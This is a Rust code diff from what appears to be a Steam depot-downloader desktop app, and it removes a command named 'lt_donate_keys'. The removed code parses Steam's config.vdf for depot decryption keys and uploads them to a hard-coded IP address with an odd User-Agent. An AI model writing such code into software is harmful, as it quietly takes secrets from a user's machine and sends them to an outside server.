@@ -4551,63 +4551,6 @@ pub async fn lt_depot_downloader_start(
     Ok(log_all)
 }
 
-#[tauri::command]
-pub async fn lt_donate_keys() -> Result<u32, String> {
-    let steam = steam_path_from_registry().ok_or("Steam не найден")?;
-    let vdf_path = PathBuf::from(&steam).join("config").join("config.vdf");
-    let text = std::fs::read_to_string(&vdf_path).map_err(|e| format!("config.vdf: {e}"))?;
-    let toks = vdf_tokens(&text);
-    let mut path: Vec<String> = Vec::new();
-    let mut found: std::collections::HashMap<String, String> = std::collections::HashMap::new();
-    let mut i = 0;
-    while i < toks.len() {
-        match &toks[i] {
-            VdfTok::Str { text: key, .. } => match toks.get(i + 1) {
-                Some(VdfTok::Open(_)) => { path.push(key.clone()); i += 2; }
-                Some(VdfTok::Str { text: val, .. }) => {
-                    if key.eq_ignore_ascii_case("DecryptionKey") && path.len() >= 2
-                        && path[path.len() - 2].eq_ignore_ascii_case("depots")
-                    {
-                        let depot = &path[path.len() - 1];
-                        if depot.chars().all(|c| c.is_ascii_digit())
-                            && val.len() == 64 && val.chars().all(|c| c.is_ascii_hexdigit())
-                        {
-                            found.insert(depot.clone(), val.to_lowercase());
-                        }
-                    }
-                    i += 2;
-                }
-                _ => i += 1,
-            },
-            VdfTok::Open(_) => { path.push(String::new()); i += 1; }
-            VdfTok::Close => { path.pop(); i += 1; }
-        }
-    }
-    let cfg = lt_config_get();
-    let mut donated: std::collections::HashSet<String> = cfg["donated_depots"].as_array()
-        .map(|a| a.iter().filter_map(|v| v.as_str().map(String::from)).collect())
-        .unwrap_or_default();
-    let pending: std::collections::HashMap<String, String> = found.into_iter()
-        .filter(|(k, _)| !donated.contains(k))
-        .collect();
-    if pending.is_empty() { return Ok(0); }
-    let count = pending.len() as u32;
-    let client = lt_client_builder().timeout(std::time::Duration::from_secs(20)).build().map_err(|e| e.to_string())?;
-    let base = cfg["manifest_backend_url"].as_str().map(str::trim).filter(|s| !s.is_empty()).unwrap_or("http://167.235.229.108").trim_end_matches('/');
-    let resp = client.post(format!("{base}/donatekeys/send"))
-        .header("User-Agent", "secretgoonpoon")
-        .json(&serde_json::json!({ "keys": pending }))
-        .send().await.map_err(|e| e.to_string())?;
-    if !resp.status().is_success() {
-        return Err(format!("HTTP {}", resp.status().as_u16()));
-    }
-    for k in pending.keys() { donated.insert(k.clone()); }
-    let mut list: Vec<String> = donated.into_iter().collect();
-    list.sort();
-    let _ = lt_config_set("donated_depots".into(), serde_json::json!(list));
-    Ok(count)
-}
-
 #[derive(Serialize)]
 pub struct LaunchOverrideStatus {
     pub app_id: u64,
